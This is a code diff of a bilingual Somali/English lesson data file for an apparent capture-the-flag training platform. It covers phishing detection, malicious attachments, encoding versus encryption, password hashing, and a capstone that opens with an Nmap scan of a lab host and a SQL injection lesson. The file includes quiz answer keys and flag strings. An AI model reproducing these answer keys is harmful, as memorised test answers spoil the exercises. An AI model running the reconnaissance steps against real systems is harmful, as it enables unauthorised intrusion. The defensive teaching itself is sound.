+            so: 'Sababta ay u Dhacdo: SPF PASS oo Been ah & Link Masking',
+            en: 'Why It Happens: Valid Auth on Attacker Domains & Masked Links',
           },
           body: {
-            so: 'Had iyo jeer dul istaag badhanka ama link-ga ka hor intaanad gujin si aad u aragto domain-ka dhabta ah ee URL Inspector Status Bar.',
-            en: 'Always inspect the underlying destination URL by hovering before clicking, comparing the visible anchor label against the actual target host.',
+            so: 'Maadaama weeraryahanku isagu si sharci ah u iibsaday domain-ka been-abuurka ah ee micros0ft-auth-help.com, wuxuu u samayn karaa SPF, DKIM, iyo DMARC dhammaantood PASS! Dabadeed wuxuu iimeelka ku dhex qariyaa badhan u eg mid rasmi ah, laakiin marka aad dul istaagto (Hover), URL-ka dhabta ahi wuxuu ku geynayaa bog xada password-kaaga.',
+            en: 'Because the attacker owns the lookalike domain, they configure valid DNS records so SPF, DKIM, and DMARC all report PASS. They then disguise the link behind an official-looking button ("Verify MFA"), hoping busy employees click without hovering to check the true destination hostname.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: URL Inspection, FIDO2 & Domain Monitoring',
+            en: 'How to Defend: Link Inspection, Phishing-Resistant MFA & Takedowns',
+          },
+          body: {
+            so: 'Nolosha dhabta ah: (1) Had iyo jeer dul istaag link-ga (Hover) ka hor intaanad gujin si aad u akhrido domain-ka saxda ah ee midigta ka horreeya "/". (2) Isticmaal FIDO2/Passkey MFA oo aan shaqeyn karin haddii domain-ku yahay micros0ft halkii microsoft. (3) Adeegso Threat Intel si loo ogaado loona xannibo domain-yada u eg shirkaddaada.',
+            en: 'Real defense relies on: (1) hovering over links to inspect the exact base domain before clicking, (2) deploying phishing-resistant FIDO2/WebAuthn security keys (which cryptographically bind to the genuine origin and refuse to sign on typosquatted domains), and (3) blocking newly registered lookalike domains at the secure web gateway.',
           },
         },
       ],
@@ -931,23 +1176,45 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
       taskNumber: 3,
       title: {
         so: 'Lifaaqyada Khatarta ah (Macros & Double Extensions)',
-        en: 'Malicious Attachments & Macro Lures',
+        en: 'Malicious Attachments, Macros & Double Extensions',
       },
       summary: {
-        so: 'Kala saar lifaaqyada nadiifka ah (PDF) iyo kuwa sida qarsoon u fuliya koodka (.docm ama .pdf.exe).',
-        en: 'Identify weaponized Office macros (.docm) and double-extension executables compared against verified SHA-256 hashes.',
+        so: 'Kala saar lifaaqyada nadiifka ah (PDF) iyo kuwa sida qarsoon u fuliya koodka malware-ka (.docm ama .pdf.exe), iyo sida SHA-256 hash loo hubiyo.',
+        en: 'Learn what weaponized Office macros and double-extension executables are, why attackers disguise payloads as invoices, and how defenders safely detonate and block malicious attachments.',
       },
       diagramType: 'phishing',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Hubinta Kordhinta Faylka & SHA-256',
-            en: 'Auditing File Extensions & Hash Reputation',
+            so: 'Waa maxay Weaponized Attachments (.docm & .pdf.exe)?',
+            en: 'What It Is: Macro-Enabled Documents & Disguised Executables',
           },
           body: {
-            so: 'Faylasha leh .docm waxay wataan VBA Macros fulin kara PowerShell, halka Invoice_Nov.pdf.exe uu yahay barnaamij qarsoon. Lifaaqyada PDF ee saxda ah waxay leeyihiin SHA-256 la hubo iyo SPF/DKIM PASS.',
-            en: 'Files ending in .docm contain executable macros, while double extensions like .pdf.exe disguise Windows binaries. Legitimate corporate PDFs pass full domain auth.',
+            so: 'Lifaaqyada iimeelka waxay noqon karaan dukumentiyo nadiif ah (sida PDF rasmi ah) ama kuwo wata kood fulin kara malware. Faylasha Microsoft Office ee ku dhammaada ".docm" ama ".xlsm" waxay wataan VBA Macros fulin kara PowerShell, halka "Double Extensions" sida Invoice_Nov.pdf.exe ay qariyaan barnaamij fulinaya malware Windows ah.',
+            en: 'Email attachments can carry hidden code execution. Office files ending in ".docm" or ".xlsm" support embedded VBA macros capable of spawning PowerShell downloaders, while double-extension filenames like "Invoice_Nov.pdf.exe" exploit hidden OS file extensions to trick users into running an executable binary.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta ay u Dhacdo: Social Engineering & Urgency',
+            en: 'Why It Happens: Urgency Lures & SHA-256 Hash Evasion',
+          },
+          body: {
+            so: 'Weeraryahannadu waxay adeegsadaan cadaadis degdeg ah ("Fadlan fur QAANSHEEGADAN saacad gudaheed haddii kale akoonka waa la xirayaa") si qofku u degdego una dhagsiiyo "Enable Content". Marka faylka la baaro, SHA-256 hash-kiisu wuxuu muujiyaa inuu yahay malware la yaqaan oo aan ka iman domain la hubo.',
+            en: 'Attackers pair malicious attachments with urgent social-engineering pretexts ("Overdue Wire Transfer — Enable Editing to view invoice") so victims bypass caution. Checking the attachment’s SHA-256 hash against threat intelligence or detaching it in a sandbox exposes the malicious dropper.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: Macro Blocking & Sandbox Analysis',
+            en: 'How to Defend: Block Internet Macros & Detonate in Sandboxes',
+          },
+          body: {
+            so: 'Difaaca dhabta ahi waa: (1) Xannibaadda VBA Macros ka yimaada internet-ka adigoo adeegsanaya Group Policy (Mark-of-the-Web). (2) Karantiilidda dhammaan lifaaqyada .exe, .zip, iyo .docm ee aan la filayn gudaha Email Gateway Sandbox ka hor intaanay gaarin kombuyuutarrada shaqaalaha. (3) U diridda lifaaqyada saxda ah kaliya marka SPF/DKIM/DMARC wada PASS yihiin hash-kuna nadiif yahay.',
+            en: 'Real-world defense enforces: (1) Microsoft Office policies blocking macros from internet-originated files (Mark-of-the-Web), (2) Secure Email Gateway rules stripping dangerous extensions (.exe, .scr, unverified .docm) and detonating unknown files in sandboxes, and (3) verifying SHA-256 hashes before releasing legitimate PDFs.',
           },
         },
       ],
@@ -976,20 +1243,42 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Triage All 5 Inbox Messages & Submit the Flag',
       },
       summary: {
-        so: 'Guji "View Site" (Fur Lab-ka), baar dhammaan 5-ta iimeel ee ku jira Sanduuqa Shirkadda, kadibna calaamadee Phishing ama Safe si uu u furmo calanka.',
-        en: 'Click View Site to open the Email Inbox Simulator, classify all 5 messages accurately, and check the unlocked forensic flag below.',
+        so: 'Baar dhammaan 5-ta iimeel ee ku jira Inbox-ka midigta ku yaalla adigoo eegaya Headers, Link URLs, iyo Attachments si aad u calaamadiso Phishing ama Safe.',
+        en: 'Audit all 5 corporate emails in the dark Inbox Simulator on the right by inspecting SMTP headers, hovering over links, and verifying attachments to unlock the forensic flag.',
       },
       diagramType: 'phishing',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Gaar Saxnaan 5/5 si aad u Furto Calanka',
-            en: 'Achieve 5/5 Accuracy to Unlock the Flag',
+            so: 'Hubi Headers-ka SMTP & Reply-To',
+            en: 'Step 1 — Switch Between Rendered View and SMTP Headers',
           },
           body: {
-            so: 'Marka aad 5/5 si sax ah u kala saarto (Phishing vs. Safe), calanka GAASHAAN{...} wuxuu isla markiiba ka soo muuqanayaa dusha sare ee Inbox-ka.',
-            en: 'Once all 5 emails are classified correctly, the GAASHAAN{...} flag banner automatically appears above the inbox.',
+            so: 'Dooro iimeel kasta oo ku jira liiska bidix ee Inbox-ka, guji "SMTP Headers" si aad u hubiso SPF, DKIM, DMARC, iyo Return-Path.',
+            en: 'Select each message in the Corporate Mail Gateway queue on the right and toggle "SMTP Headers" to inspect SPF, DKIM, DMARC, and Reply-To alignment.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Dul Istaag Link-yada & Eeg Lifaaqyada',
+            en: 'Step 2 — Hover Links & Inspect Attachment Extensions/Hashes',
+          },
+          body: {
+            so: 'Haddii iimeelku leeyahay badhan ama link, dul istaag si aad u aragto domain-ka dhabta ah. Haddii uu wato lifaaq, eeg kordhinta (.docm / .pdf) iyo SHA-256.',
+            en: 'Hover your cursor over embedded links to reveal typosquatted URLs in the status bar, and verify attachment extensions and SHA-256 reputation.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Gaar Saxnaan 5/5 si uu u Furmo Calanka',
+            en: 'Step 3 — Quarantine Phishing & Release Safe Mail (5/5)',
+          },
+          body: {
+            so: 'Guji "Quarantine Phishing" iimeelaha khatarta ah iyo "Release Safe Mail" kuwa saxda ah. Markaad gaarto 5/5, calanka GAASHAAN{...} wuxuu ka soo baxayaa dusha sare ee Inbox-ka.',
+            en: 'Click "Quarantine" on malicious lures and "Release" on legitimate corporate mail. Once 5/5 are accurate, the GAASHAAN{...} flag banner unlocks automatically.',
           },
         },
       ],
@@ -1006,8 +1295,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           },
           acceptedAnswers: ['GAASHAAN{ph1sh_h34d3r_d3t3ct1v3}'],
           hint: {
-            so: 'Fur Lab-ka (View Site) kadibna baar Headers iyo URL-ka dhammaan 5-ta iimeel.',
-            en: 'Open View Site and classify all 5 messages using SMTP headers and hover URL inspection.',
+            so: 'Kala saar dhammaan 5-ta iimeel ee ku jira Inbox-ka midigta adigoo eegaya Headers iyo URLs.',
+            en: 'Classify all 5 messages in the Inbox Simulator on the right using SMTP headers and URL hover inspection.',
           },
           xpReward: 100,
           isFlagQuestion: true,
@@ -1026,20 +1315,42 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Encoding (Base64 & Hex) vs. Encryption',
       },
       summary: {
-        so: 'Baro sababta Base64 iyo Hexadecimal aanay u ahayn sir amni oo qarsoon furaha la’aan.',
-        en: 'Understand why Base64 and Hex are reversible encodings rather than cryptographic protection.',
+        so: 'Baro waxa ay yihiin Encoding iyo Encryption, sababta aan Base64/Hex loogu ilaalin karin sirta shirkadda, iyo sida loo adeegsado sir dhab ah.',
+        en: 'Understand the fundamental difference between data encoding (Base64/Hex) and cryptographic encryption, why attackers love hiding commands in Base64, and how to defend properly.',
       },
       diagramType: 'crypto',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Base64 iyo Hex waa Laba-Dhinac (Reversible)',
-            en: 'Reversible Representations Without a Secret Key',
+            so: 'Waa maxay Encoding (Base64 & Hexadecimal)?',
+            en: 'What It Is: Data Representation Without a Secret Key',
           },
           body: {
-            so: 'Base64 iyo Hex waxay kaliya u beddelaan xogta qaab qoraal ah oo nidaamyadu isugu gudbin karaan. Qof kasta wuu furi karaa furaha la’aan.',
-            en: 'Base64 and Hex convert binary bytes into safe ASCII characters for transport. Anyone can decode them instantly without any secret key.',
+            so: 'Encoding waa hab xogta (binary bytes) loogu beddelo qaab qoraal ASCII ah si ay nidaamyadu isugu gudbin karaan iyadoo aanay xogtu kharribmin (sida dirista sawir ama kood gudaha JSON/HTTP). Base64 iyo Hexadecimal ma adeegsadaan wax fure sir ah (Secret Key), taasoo ka dhigan in qof kasta uu isla markiiba dib u furi karo (Decode).',
+            en: 'Encoding transforms binary data into safe ASCII characters (such as Base64 A-Za-z0-9+/= or Hex 0-9a-f) so transport protocols do not corrupt bytes. Neither Base64 nor Hex uses a secret key—anyone who sees an encoded string can decode it instantly.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta ay u Dhacdo Halista: Qarinta Koodka Malware & Sirta Khamaarka ah',
+            en: 'Why It Happens: Mistaking Obfuscation for Security',
+          },
+          body: {
+            so: 'Labo dhibaato ayaa dhaca nolosha dhabta ah: (1) Barnaamij-sameeyayaasha aan khibradda lahayn waxay password-yada ama API keys ku qariyaan Base64 iyagoo moodaya inay sir tahay ("Security by obscurity"), kadibna weeraryahanadu way furaan. (2) Weeraryahannadu waxay amarada PowerShell ama C2 payloads ku qariyaan Base64/Hex si ay uga dhuuntaan baaritaanka degdegga ah ee logs-ka.',
+            en: 'Two common failures occur in practice: (1) developers store API tokens or secrets in Base64 thinking it protects them, only for attackers to decode them trivially; and (2) threat actors wrap PowerShell downloaders or C2 flags in Base64/Hex to evade naive keyword filters in security logs.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: Authenticated Encryption & Log Decoding',
+            en: 'How to Defend: True Encryption & Automated Log Decoding',
+          },
+          body: {
+            so: 'Si aad u ilaaliso sirta: (1) Weligaa ha ku kaydin password ama token Base64/Hex ahaan—mar walba adeegso Authenticated Encryption (sida AES-256-GCM) oo leh fure qarsoon oo ku jira KMS/Vault. (2) Dhanka Blue Team-ka, u sheeg SIEM-kaaga inuu si toos ah u furo (Decode) Base64/Hex-ka soo baxa logs-ka si loo arko amarada qarsoon.',
+            en: 'In production systems: (1) never rely on Base64 or Hex for confidentiality—always use authenticated encryption like AES-256-GCM with keys stored in a hardware KMS/Vault; and (2) configure SIEM ingestion pipelines to automatically flag and decode suspicious Base64/Hex command-line blobs.',
           },
         },
       ],
@@ -1097,20 +1408,42 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Classical Caesar Ciphers & Modern AES-GCM',
       },
       summary: {
-        so: 'Kala saar tabar-darrida Caesar Shift iyo xoogga authenticated encryption ee AES-GCM.',
-        en: 'Compare weak classical shift ciphers against modern 256-bit AES-GCM with 96-bit random IVs.',
+        so: 'Kala saar sababta Caesar Cipher uu ilbiriqsiyo gudahood u jabo iyo sida AES-256-GCM oo wata 96-bit IV u ilaaliyo sirta iyo saxnaanta xogta.',
+        en: 'Compare why classical substitution ciphers break via brute force in milliseconds against why modern AES-256-GCM with unique nonces provides confidentiality and tamper detection.',
       },
       diagramType: 'crypto',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Sida Caesar Shift u Shaqeeyo',
-            en: 'Breaking Caesar Shift Ciphers',
+            so: 'Waa maxay Caesar Cipher vs. AES-256-GCM?',
+            en: 'What It Is: Substitution Ciphers vs. AEAD Block Ciphers',
           },
           body: {
-            so: 'Caesar Cipher wuxuu xaraf kasta u wareejiyaa dhowr boos (tusaale Shift +3: A waxay noqotaa D). Maadaama alifbeetada Ingiriisku tahay 26 xaraf, 26 tijaabo gudahood ayaa lagu furaa.',
-            en: 'Caesar shifts each alphabet letter by a constant offset (e.g., +3 turns G into J). Because only 26 shifts exist, brute-forcing takes milliseconds.',
+            so: 'Caesar Cipher waa hab sirayn qadiimi ah oo xaraf kasta u wareejiya tiro go’an (tusaale Shift +3: G waxay noqotaa J). Dhanka kale, AES-256-GCM waa heerka caalamiga ah ee sirta casriga ah (Authenticated Encryption with Associated Data), oo adeegsada fure 256-bit ah iyo IV/Nonce gaar ah si qoraal isku mid ahi mar walba u soo saaro natiijo sir ah oo kala duwan.',
+            en: 'A Caesar Cipher shifts each letter of the alphabet by a fixed offset (e.g., +3 turns A into D). By contrast, AES-256-GCM is a modern Authenticated Encryption (AEAD) cipher using a 256-bit secret key and a random 96-bit IV/nonce to guarantee both secrecy and integrity verification.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta ay u Dhacaan Jebinta Ciphers & IV Reuse',
+            en: 'Why It Happens: Tiny Keyspaces & Nonce Reuse Mistakes',
+          },
+          body: {
+            so: 'Caesar Cipher wuxuu leeyahay oo keliya 26 fure oo suurtogal ah (alifbeetada Ingiriiska), sidaas darteed kombuyuutarku wuxuu tijaabiyaa dhammaan 26-ka ilbiriqsiyo gudahood. Xitaa AES-GCM haddii barnaamij-sameeyuhu dib u isticmaalo isla IV-ga marar badan isagoo adeegsanaya hal fure, weeraryahannadu waxay soo saari karaan furaha xaqiijinta (GHASH key) waxayna beddeli karaan xogta.',
+            en: 'Because the English alphabet only has 26 letters, Caesar ciphers have a tiny keyspace of 26 shifts—making brute-forcing trivial. Even with strong AES-256-GCM, reusing the same 96-bit IV twice under the same key catastrophically leaks XOR plaintexts and breaks authentication.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: CSPRNG Nonces & Standard WebCrypto',
+            en: 'How to Defend: Fresh Random IVs & Vetted Crypto Libraries',
+          },
+          body: {
+            so: 'Nolosha dhabta ah: (1) Weligaa ha dhisin algorithm sirayn oo adiga kuu gaar ah ("Don’t roll your own crypto")—isticmaal maktabado la hubiyay sida WebCrypto API, OpenSSL, ama libsodium. (2) Mar walba u samee 96-bit IV cusub oo random ah (crypto.getRandomValues) fariin kasta oo AES-GCM ah oo la siro.',
+            en: 'Real-world defense mandates: (1) never invent custom cryptography—use vetted standard primitives such as AES-256-GCM or ChaCha20-Poly1305 via WebCrypto or libsodium; and (2) always generate a fresh cryptographically random 96-bit IV per encryption operation.',
           },
         },
       ],
@@ -1124,8 +1457,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           placeholder: { so: '__', en: '__' },
           acceptedAnswers: ['26'],
           hint: {
-            so: 'Tirada xarfaha alifbeetada Ingiriiska (ku qoran Tallaabada 1).',
-            en: 'Total letters in the English alphabet (stated in Step 1).',
+            so: 'Tirada xarfaha alifbeetada Ingiriiska (ku qoran Tallaabada 2).',
+            en: 'Total letters in the English alphabet (stated in Step 2).',
           },
           xpReward: 15,
         },
@@ -1139,20 +1472,42 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Weak Password Hashing vs. Argon2id & TLS 1.3',
       },
       summary: {
-        so: 'Sababta unsalted MD5/SHA-1 u fashilmaan iyo sida TLS 1.3 (1-RTT) u dhisto xiriir sir ah.',
-        en: 'Learn why fast unsalted hashes fall to wordlists and how TLS 1.3 establishes forward-secret keys.',
+        so: 'Sababta unsalted MD5/SHA-1 u fashilmaan marka database la xado, doorka Salt iyo Argon2id, iyo sida TLS 1.3 (1-RTT) u dhisto xiriir sir ah internet-ka.',
+        en: 'Learn why fast unsalted password hashes fall to dictionary cracking, how memory-hard Argon2id + random salts protect users, and how TLS 1.3 establishes forward-secret HTTPS sessions.',
       },
       diagramType: 'crypto',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Sababta Argon2id loogu Beddelay MD5',
-            en: 'Why Modern Systems Mandate Argon2id',
+            so: 'Waa maxay Cryptographic Hashing & TLS 1.3?',
+            en: 'What It Is: One-Way Password Hashes & Encrypted Transport',
           },
           body: {
-            so: 'Hash-yada degdegga ah ee MD5 iyo SHA-1 waxay u nugul yihiin Dictionary Attacks. Nidaamyada casriga ah waxay adeegsadaan Argon2id oo leh Salt u gaar ah.',
-            en: 'Fast unsalted hashes (MD5, SHA-1) can be brute-forced at billions of guesses per second. Modern applications store salted Argon2id hashes.',
+            so: 'Hashing waa hab hal dhinac ah (One-Way) oo password-ka u beddela farriin go’an oo aan dib loo furin. Dhanka kale, TLS 1.3 waa hab-maamuuska qarsoodiga ah ee HTTPS ee xaqiijiya aqoonsiga server-ka (X.509 Certificate) isla markaana dhexmara client iyo server iyadoo la adeegsanayo ECDHE key exchange si loo dhiso xiriir sir ah hal wareeg (1-RTT) gudahood.',
+            en: 'Password hashing computes a one-way digest stored instead of plaintext passwords. Meanwhile, TLS 1.3 is the modern transport security protocol behind HTTPS, using ephemeral ECDHE key exchange and X.509 certificates to establish forward-secret AES-GCM encrypted channels in a single round-trip (1-RTT).',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta ay u Dhacdo: Unsalted MD5/SHA-1 & Dictionary Attacks',
+            en: 'Why It Happens: Fast Unsalted Hashes Fall to GPU Wordlists',
+          },
+          body: {
+            so: 'MD5 iyo SHA-1 waxaa loo dhisay inay aad u dheereeyaan. Haddii database la jabsado iyagoo ku kaydsan MD5 bilaa Salt ah, GPUs casri ahi waxay tijaabin karaan balaayiin password ilbiriqsigii iyagoo adeegsanaya Dictionary Attacks (sida rockyou.txt), iyagoo isla markiiba hela password-yada daciifka ah.',
+            en: 'MD5 and SHA-1 were engineered for raw speed—not password storage. If an attacker dumps an unsalted MD5 user table, modern GPUs test billions of dictionary passwords per second, cracking weak or reused credentials almost instantaneously.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: Argon2id + Unique Salt + TLS 1.3',
+            en: 'How to Defend: Memory-Hard Argon2id & Forward-Secret TLS 1.3',
+          },
+          body: {
+            so: 'Nolosha dhabta ah: (1) U adeegso kaydinta password-yada algorithm-yada gaabiyaha ah ee memory-hard sida Argon2id (ama bcrypt) oo leh Salt u gaar ah isticmaale kasta si loo jebiyo Rainbow Tables. (2) Ku xaddid server-rada web-ka TLS 1.3 oo leh Forward Secrecy si xitaa haddii furaha server-ka la xado mustaqbalka aan loo furi karin xogtii hore.',
+            en: 'Real-world defense requires: (1) storing passwords exclusively with memory-hard Key Derivation Functions like Argon2id (or bcrypt) paired with a unique cryptographic salt per user, and (2) enforcing TLS 1.3 with ECDHE Perfect Forward Secrecy so past HTTPS captures remain undecryptable even if long-term keys are later compromised.',
           },
         },
       ],
@@ -1166,8 +1521,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           placeholder: { so: '________', en: '________' },
           acceptedAnswers: ['argon2id', 'argon2', 'bcrypt'],
           hint: {
-            so: 'Eeg Tallaabada 1: Nidaamyada casriga ah waxay adeegsadaan A______d.',
-            en: 'Check Step 1: Modern apps use A______d.',
+            so: 'Eeg Tallaabada 3: isticmaal A______d.',
+            en: 'Check Step 3: memory-hard A______d.',
           },
           xpReward: 15,
         },
@@ -1178,23 +1533,45 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
       taskNumber: 4,
       title: {
         so: 'Fur Base64, Hex, Caesar & Gudbi Calanka',
-        en: 'Decode the Cipher Payload & Submit the Flag',
+        en: 'Decode Payloads, Crack Hashes & Submit Flag',
       },
       summary: {
-        so: 'Fur Lab-ka Cryptography, tijaabi furista Base64/Hex/Caesar Shift +3, jebi hash, kadibna hoos ku hubi calanka.',
-        en: 'Open the Cryptography Workbench, decode the intercepted Base64/Hex/Caesar payload, crack a weak hash, and verify the flag below.',
+        so: 'Adeegso Cryptography Workbench-ka midigta ku yaalla si aad u furto C2 payload-ka Base64/Hex/Caesar, u jebiso hash daciif ah, u sirayso AES-GCM, una gudbiso calanka.',
+        en: 'Use the dark Cryptography Workbench on the right to decode the intercepted Base64/Hex/Caesar payload, run a dictionary hash attack, encrypt with WebCrypto AES-GCM, and check the flag.',
       },
       diagramType: 'crypto',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Ku Fur Base64, Hex ama Caesar Shift +3',
-            en: 'Reveal the Flag on the Crypto Workbench',
+            so: 'Fur Payloads-ka Base64, Hex, ama Caesar Shift +3',
+            en: 'Step 1 — Decode Intercepted Base64, Hex, or Caesar Cipher',
           },
           body: {
-            so: 'Guji "Open Lab" (Fur Lab-ka), taabo "Decode Base64" ama "Decode Hex" si aad u aragto calanka qarsoon GAASHAAN{...}.',
-            en: 'Click Open Lab, then click Decode Base64, Decode Hex, or set Caesar Shift to 3 to reveal the GAASHAAN{...} flag.',
+            so: 'Tab-ka koowaad ee Workbench-ka midig, guji "Decode Base64" ama "Decode Hex" (ama u dhig Caesar Shift 3) si aad u soo saarto calanka qarsoon ee GAASHAAN{...}.',
+            en: 'In the Ciphers & AES tab on the right, click Decode Base64, Decode Hex, or adjust Caesar Shift to 3 to reveal the GAASHAAN{...} flag.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Tijaabi WebCrypto AES-256-GCM & Dictionary Hash Cracker',
+            en: 'Step 2 — Encrypt with AES-256-GCM & Crack Weak Hash',
+          },
+          body: {
+            so: 'Guji "Encrypt with AES-256-GCM" si aad u aragto IV-ga iyo ciphertext-ka, kadibna u gudub tab-ka Hashing si aad u jebiso MD5/SHA-1 adigoo adeegsanaya wordlist-ka.',
+            en: 'Run live WebCrypto AES-256-GCM encryption, then switch to the Hashing tab and launch the Dictionary Attack against the leaked unsalted hashes.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Dhameystir TLS 1.3 Handshake Simulator',
+            en: 'Step 3 — Step Through All 4 Stages of TLS 1.3 Handshake',
+          },
+          body: {
+            so: 'Tab-ka TLS 1.3, ku soco dhammaan 4-ta tallaabo laga bilaabo ClientHello ilaa Application Data si aad u dhammaystirto dhammaan hadafyada cryptography.',
+            en: 'Advance through all 4 stages in the TLS 1.3 tab from ClientHello to encrypted Application Data, then submit the uncovered flag below.',
           },
         },
       ],
@@ -1211,8 +1588,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           },
           acceptedAnswers: ['GAASHAAN{cr7pt0_c43s4r_h3x_br34k}'],
           hint: {
-            so: 'Fur Lab-ka kadibna ku dhufo badhanka "Decode Base64".',
-            en: 'Open the Lab and click the Decode Base64 button.',
+            so: 'Gudaha Workbench-ka midig, guji badhanka "Decode Base64".',
+            en: 'Click the Decode Base64 button inside the Cryptography Workbench on the right.',
           },
           xpReward: 100,
           isFlagQuestion: true,
@@ -1231,22 +1608,44 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Phase 1: Boss Machine Reconnaissance (Nmap)',
       },
       summary: {
-        so: 'Isku dar dhammaan xirfadahaaga Red Team iyo Blue Team si aad u xalliso howlgalka ugu dambeeya ee titan-core-01.',
-        en: 'Combine port scanning, SQL exploitation, flag verification, and SIEM egress blocking against titan-core-01.',
+        so: 'Bilow howlgalka ugu dambeeya ee Operation Blackout adigoo fahmaya qaab-dhismeedka Attack Chain-ka iyo sida Nmap u soo bandhigo adeegyada ku yaalla titan-core-01 (10.10.9.50).',
+        en: 'Begin Operation Blackout by learning how full-scope engagements combine external reconnaissance with service mapping against the target machine titan-core-01 (10.10.9.50).',
       },
       diagramType: 'capstone',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Helitaanka Port-yada titan-core-01 (10.10.9.50)',
-            en: 'Enumerating Exposed Services on 10.10.9.50',
+            so: 'Waa maxay Cyber Kill-Chain & Operation Blackout?',
+            en: 'What It Is: Multi-Stage Red & Blue Team Engagement',
           },
           body: {
-            so: 'Marka hore ku baar mashiinka Boss-ka amarka nmap -sV 10.10.9.50 si aad u ogaato in Port 8080 (Titan Portal) uu furan yahay oo leeyahay /api/vault SQLi.',
-            en: 'Start by running nmap -sV 10.10.9.50 to discover open Port 8080 hosting the vulnerable Titan Portal Node.js service.',
+            so: 'Weerarrada dhabta ah ma ku eka hal khalad oo keliya; waa silsilad tallaabooyin isku xiran (Kill-Chain) oo ka bilaabata helitaanka port-yada (Recon), u gudubta jabsiga web-ka (Exploitation), kadibna laga difaaco xatooyada xogta (SIEM Containment). Mashiinka titan-core-01 (10.10.9.50) wuxuu isku daraa dhammaan xirfadahaas.',
+            en: 'Real-world incidents rarely stop at one bug—they unfold as a multi-stage kill-chain combining discovery, exploitation, credential extraction, and defensive containment. Operation Blackout challenges you to execute and defend the complete chain on titan-core-01 (10.10.9.50).',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta & Sida Weerarku u Bilaabmo: Exposed Port 8080',
+            en: 'Why It Happens: Unmonitored Development Ports Exposed on Titan Core',
+          },
+          body: {
+            so: 'Marka aad ku oroddo "nmap -sV 10.10.9.50", waxaad ogaanaysaa in inkasta oo SSH (Port 22) uu xiran yahay oo adeegsado Key-Only auth, haddana Port 8080 uu furan yahay oo uu ku shaqaynayo adeegga Titan Portal Node.js oo leh endpoint aan la hubin (/api/vault).',
+            en: 'Running "nmap -sV 10.10.9.50" shows that while SSH (Port 22) enforces key-only auth, an internal-style Node.js service called Titan Portal is exposed on TCP Port 8080 with an unhardened /api/vault database route.',
           },
           codeSnippet: 'nmap -sV 10.10.9.50',
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: Periodic External Scans & Egress Controls',
+            en: 'How to Defend: Continuous Attack Surface Monitoring',
+          },
+          body: {
+            so: 'Nolosha dhabta ah, kooxaha Blue Team waxay toddobaad walba sameeyaan sawirid Nmap ah oo ay ku hubinayaan mashiinnadooda (External Attack Surface Management) si loo xiro port kasta oo tijaabo ah (sida 8080) ka hor intaanay weeraryahannadu helin.',
+            en: 'In production operations, Blue Teams run automated external Nmap sweeps weekly (Attack Surface Management) to detect and bind non-standard development ports like 8080 to localhost or internal VPNs before attackers discover them.',
+          },
         },
       ],
       comparisonTable: {
@@ -1295,8 +1694,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           placeholder: { so: '__.__._.__', en: '__.__._.__' },
           acceptedAnswers: ['10.10.9.50'],
           hint: {
-            so: 'Eeg Tallaabada 1: nmap -sV 10.10.9.__.',
-            en: 'Check Step 1: nmap -sV 10.10.9.__.',
+            so: 'Eeg Tallaabada 2: nmap -sV 10.10.9.__.',
+            en: 'Check Step 2: nmap -sV 10.10.9.__.',
           },
           xpReward: 20,
         },
@@ -1310,20 +1709,42 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Phase 2: Exploiting Titan Portal (:8080) via SQLi',
       },
       summary: {
-        so: 'Ka faa’iidayso daldaloolka SQLi ee Port 8080 si aad u soo saarto sirta admin_root iyo IP-ga soc_relay.',
-        en: 'Inject a boolean bypass payload into /api/vault to reveal both the admin flag and the attacker egress IP.',
+        so: 'Faham sida jilicsanaanta SQL Injection ee Port 8080 ay u soo saarto xogta sirta ah ee admin_root iyo xogta weerarka socda ee soc_relay.',
+        en: 'Learn how the unparameterized /api/vault lookup on Port 8080 exposes both privileged administrator secrets and telemetry pointing to an active C2 exfiltration channel.',
       },
       diagramType: 'sqli',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Daabacaadda Miiska Vault',
-            en: 'Dumping the Vault Table Rows',
+            so: 'Waa maxay Daldaloolka /api/vault ee Titan Portal?',
